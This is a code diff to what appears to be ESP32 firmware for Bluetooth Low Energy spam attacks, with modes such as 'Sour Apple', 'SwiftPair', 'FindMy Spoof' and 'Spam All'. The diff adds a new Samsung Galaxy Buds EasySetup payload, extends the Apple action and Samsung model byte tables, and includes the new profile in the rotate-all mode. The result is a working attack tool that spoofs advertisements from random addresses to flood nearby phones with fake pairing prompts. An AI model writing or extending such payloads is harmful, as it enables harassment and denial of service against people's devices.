@@ -15,12 +15,14 @@
 
 const char* const kBleAttackNames[] = {
     "Sour Apple", "Apple Juice", "SwiftPair", "Samsung",
-    "Fast Pair",  "Flipper",     "Spam All",  "FindMy Spoof"};
+    "Fast Pair",  "Flipper",     "Spam All",  "FindMy Spoof",
+    "Samsung Buds"};
 const char* const kBleAttackDetails[] = {
     "Apple action proximity spam", "Apple device proximity spam",
     "Microsoft Swift Pair advertiser", "Samsung Galaxy watch advertiser",
     "Google Fast Pair advertiser", "Flipper Zero-style advertiser",
-    "Rotate every BLE spam profile", "AirTag offline-finding advertiser"};
+    "Rotate every BLE spam profile", "AirTag offline-finding advertiser",
+    "Samsung EasySetup Buds advertiser"};
 constexpr int kBleAttackModeCount =
     static_cast<int>(sizeof(kBleAttackNames) / sizeof(kBleAttackNames[0]));
 
@@ -44,12 +46,27 @@ uint32_t bleAttackStartFailures = 0;
 int bleAttackAllIndex = 0;
 
 #if AWOK_BLE_ATTACK_SUPPORTED
-const uint8_t kBleAppleActions[] = {0x27, 0x09, 0x02, 0x1E, 0x2B,
-                                    0x2F, 0x01, 0x06, 0x20};
+const uint8_t kBleAppleActions[] = {
+    0x27, 0x09, 0x02, 0x1E, 0x2B, 0x2F, 0x01, 0x06, 0x20,
+    0x05, 0x0D, 0x14, 0x2D, 0xC0};  // HaleHound Sour Apple action types
 const uint8_t kSamsungWatchModels[] = {
     0x1A, 0x02, 0x03, 0x06, 0x07, 0x08, 0x09, 0x0B, 0x0C,
     0x11, 0x12, 0x14, 0x16, 0x17, 0x1C, 0x1D, 0x20};
-const int kBleAllProfiles[] = {0, 1, 2, 3, 4, 5, 7};
+const uint8_t kSamsungBudsIds[][3] = {
+    {0xEE, 0x7A, 0x01}, {0x9B, 0x7A, 0x01}, {0x9B, 0x7A, 0x02},
+    {0x4E, 0x85, 0x01}, {0x4E, 0x85, 0x02}, {0x4E, 0x85, 0x03},
+    {0xA7, 0x2F, 0x01}, {0xA7, 0x2F, 0x02}, {0xA7, 0x2F, 0x03},
+    {0x74, 0x87, 0x01}, {0x74, 0x87, 0x02}, {0x74, 0x87, 0x03},
+    {0xAE, 0x59, 0x01}, {0xAE, 0x59, 0x02}, {0xAE, 0x59, 0x03},
+    {0x53, 0xD4, 0x01}, {0x53, 0xD4, 0x02}, {0xB6, 0xC4, 0x01},
+    {0xB6, 0xC4, 0x02}, {0x11, 0xA0, 0x01}};
+constexpr int kSamsungBudsIdCount =
+    static_cast<int>(sizeof(kSamsungBudsIds) / sizeof(kSamsungBudsIds[0]));
+const uint8_t kSamsungBudsHdr[] = {0x42, 0x09, 0x81, 0x02, 0x14,
+                                   0x15, 0x03, 0x21, 0x01, 0x09};
+const uint8_t kSamsungBudsTail[] = {0x06, 0x3C, 0x94, 0x8E, 0x00,
+                                    0x00, 0x00, 0x00, 0xC7, 0x00};
+const int kBleAllProfiles[] = {0, 1, 2, 3, 4, 5, 7, 8};
 constexpr int kBleAllProfileCount =
     static_cast<int>(sizeof(kBleAllProfiles) / sizeof(kBleAllProfiles[0]));
 
@@ -83,7 +100,9 @@ size_t buildBleAttackAdv(int profile, uint8_t* out) {
           {0x02, 0x20}, {0x0F, 0x20}, {0x13, 0x20}, {0x14, 0x20},
           {0x0E, 0x20}, {0x0A, 0x20}, {0x00, 0x55}, {0x0C, 0x20},
           {0x11, 0x20}, {0x05, 0x20}, {0x10, 0x20}, {0x09, 0x20},
-          {0x17, 0x20}, {0x12, 0x20}, {0x16, 0x20}};
+          {0x17, 0x20}, {0x12, 0x20}, {0x16, 0x20},
+          {0x19, 0x20}, {0x24, 0x20}, {0x03, 0x20},
+          {0x0B, 0x20}, {0x06, 0x20}, {0x1C, 0x20}};
       const uint8_t* model = kModels[esp_random() % (sizeof(kModels) / 2)];
       out[0] = 0x14;
       out[1] = 0xFF;
@@ -184,6 +203,24 @@ size_t buildBleAttackAdv(int profile, uint8_t* out) {
       for (int i = 7; i < 31; ++i) out[i] = bleAttackRandByte();
       return 31;
     }
+    case 8: {  // Samsung Galaxy Buds EasySetup (HaleHound payload)
+      out[0] = 0x02;
+      out[1] = 0x01;
+      out[2] = 0x06;
+      out[3] = 0x1B;  // AD length: 27 bytes follow
+      out[4] = 0xFF;
+      out[5] = 0x75;  // Samsung company ID (low)
+      out[6] = 0x00;
+      memcpy(out + 7, kSamsungBudsHdr, sizeof(kSamsungBudsHdr));
+      const uint8_t* id =
+          kSamsungBudsIds[esp_random() % static_cast<uint32_t>(kSamsungBudsIdCount)];
+      out[17] = id[0];
+      out[18] = id[1];
+      out[19] = 0x01;  // separator
+      out[20] = id[2];
+      memcpy(out + 21, kSamsungBudsTail, sizeof(kSamsungBudsTail));
+      return 31;
+    }
     default:
       return 0;
   }
@@ -212,6 +249,7 @@ void emitBleAttackAdvertisement() {
   NimBLEDevice::setOwnAddr(addr);
   NimBLEDevice::setOwnAddrType(BLE_OWN_ADDR_RANDOM);
 
+  adv->clearData();
   adv->setConnectableMode(BLE_GAP_CONN_MODE_NON);
   adv->setDiscoverableMode(BLE_GAP_DISC_MODE_NON);
   adv->setMinInterval(0x20);
